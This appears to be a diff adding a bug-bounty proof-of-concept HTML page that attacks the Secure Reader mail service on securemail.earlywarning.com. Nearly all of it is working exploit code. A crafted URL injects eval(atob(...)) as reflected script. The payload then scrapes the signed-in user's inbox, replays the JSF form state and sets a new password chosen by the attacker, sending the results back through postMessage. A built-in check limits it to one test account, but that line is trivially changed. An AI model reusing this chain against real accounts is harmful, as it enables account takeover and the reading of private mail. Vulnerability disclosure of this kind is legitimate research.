@@ -1,0 +1,34 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>PoC 2725d: attacker page</title>
+<h2>PoC: one click on "Continue" on securemail.earlywarning.com gives the account away</h2>
+<p>Security test for the Early Warning bug bounty program. This page is on another origin: <b id="o"></b></p>
+<p>Your own test account (the code changes the password of this account only, and does nothing for any other): <input id="a" size="45" value="xenoids+ew-q2335@wearehackerone.com"></p>
+<p>Password the attacker wants to set: <input id="n" size="25" value="OneClick2725!pw3"></p>
+<p><button id="go">1. Open the payload link</button> Opened at: <b id="t">-</b></p>
+<p><button id="real">2. Open the real Secure Reader and sign in there</button></p>
+<p>3. 29 min 40 s after step 1 the first window says "Your session is about to expire". Press Continue there within 25 seconds. Nothing is typed in that window.</p>
+<h3>Received from the payload window (shown here only, sent nowhere):</h3><pre id="r" style="font-size:16px;white-space:pre-wrap">nothing yet</pre>
+<script id="payload" type="text/plain">clearTimeoutTimers();closeTimeoutModal();
+var s={signedInAs:"",inboxText:"",newPasswordSetByAttacker:"",log:[]};
+function send(){opener.postMessage(s,"*")}
+function val(d,n){var e=d.getElementsByName(n)[0];return e?e.value:""}
+async function req(p,o){var i=o?{method:"POST",body:new URLSearchParams(o)}:{},r=await fetch("/securereader/"+p,i);if(r.status==502)r=await fetch("/securereader/"+p,i);var h=await r.text();s.log.push((o?"POST ":"GET ")+p+" = "+r.status+" "+r.url);send();return new DOMParser().parseFromString(h,"text/html")}
+async function takeover(){
+  var d=await req("inbox.jsf"),u=d.getElementById("authUser");s.signedInAs=u?u.textContent:"nobody";
+  d.querySelectorAll("script,style").forEach(function(e){e.remove()});
+  s.inboxText=d.body.textContent.replace(/\s+/g," ").trim();send();
+  if(s.signedInAs!==TARGET){s.log.push("not the test account, stopped");return send()}
+  var b=d.querySelector('input[type=submit][name^="inbox:j_idt"]').name,o={inbox:"inbox","inbox:folderSelector_activeIndex":"0","javax.faces.ViewState":val(d,"javax.faces.ViewState")};o[b]="Continue";
+  var c=await req("inbox.jsf",o);
+  s.log.push("password fields in the form: "+[].map.call(c.querySelectorAll("input[type=password]"),function(e){return e.name}).join(", "));
+  var e=await req("changepwd.jsf",{dialog:"dialog","dialog:password":NEWPW,"dialog:confirm":NEWPW,"dialog:continueButton":"dialog:continueButton",init:"true","javax.faces.ViewState":val(c,"javax.faces.ViewState")});
+  var w=e.getElementById("authUser");if(w){s.newPasswordSetByAttacker=NEWPW;s.log.push("page after the change: inbox of "+w.textContent)}else s.log.push("no inbox after the change");
+  send()}
+alert(document.domain);takeover().catch(function(e){s.log.push(""+e);send()});throw "stop"</script>
+<script>
+o.textContent=location.origin;
+go.onclick=function(){var code=btoa("var TARGET="+JSON.stringify(a.value.trim())+",NEWPW="+JSON.stringify(n.value)+";"+document.getElementById("payload").textContent);
+window.open("https://securemail.earlywarning.com/securereader;q7zk'-eval(atob(location.hash.slice(1)))-'/login.jsf#"+code,"ewx","width=900,height=700,left=420,top=100");t.textContent=new Date().toISOString()};
+real.onclick=function(){window.open("https://securemail.earlywarning.com/securereader/init.jsf?brand=bc234cf5","_blank")};
+addEventListener("message",function(e){if(e.origin!=="https://securemail.earlywarning.com")return;r.textContent="sender origin: "+e.origin+"\n"+JSON.stringify(e.data,null,2)});
+</script>
